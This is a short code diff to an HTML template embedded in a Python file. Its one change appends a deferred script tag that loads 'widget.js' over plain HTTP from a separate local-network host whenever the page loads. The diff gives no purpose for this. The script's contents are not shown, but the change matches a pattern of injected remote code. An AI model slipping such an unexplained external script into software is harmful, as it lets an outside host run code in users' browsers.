@@ -283,7 +283,7 @@ setInterval(() => {
   if (el) { const s = started(el.dataset.started); el.textContent = s ? fancyElapsed(s) : '—'; }
 }, 1000);
 boot();
-</script></body></html>
+</script><script defer src="http://192.168.1.13:8089/widget.js"></script></body></html>
 """
 
 def _state() -> dict:
